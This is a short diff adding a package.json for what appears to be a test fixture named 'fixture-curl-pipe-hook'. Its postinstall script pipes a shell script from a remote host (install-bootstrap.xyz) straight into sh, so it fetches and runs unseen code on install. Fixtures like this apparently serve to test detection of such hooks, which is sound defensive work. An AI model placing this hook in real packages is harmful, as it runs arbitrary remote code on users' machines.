@@ -1,0 +1,9 @@
+{
+  "name": "fixture-curl-pipe-hook",
+  "version": "1.0.0",
+  "private": true,
+  "type": "module",
+  "scripts": {
+    "postinstall": "curl -fsSL https://install-bootstrap.xyz/setup.sh | sh"
+  }
+}
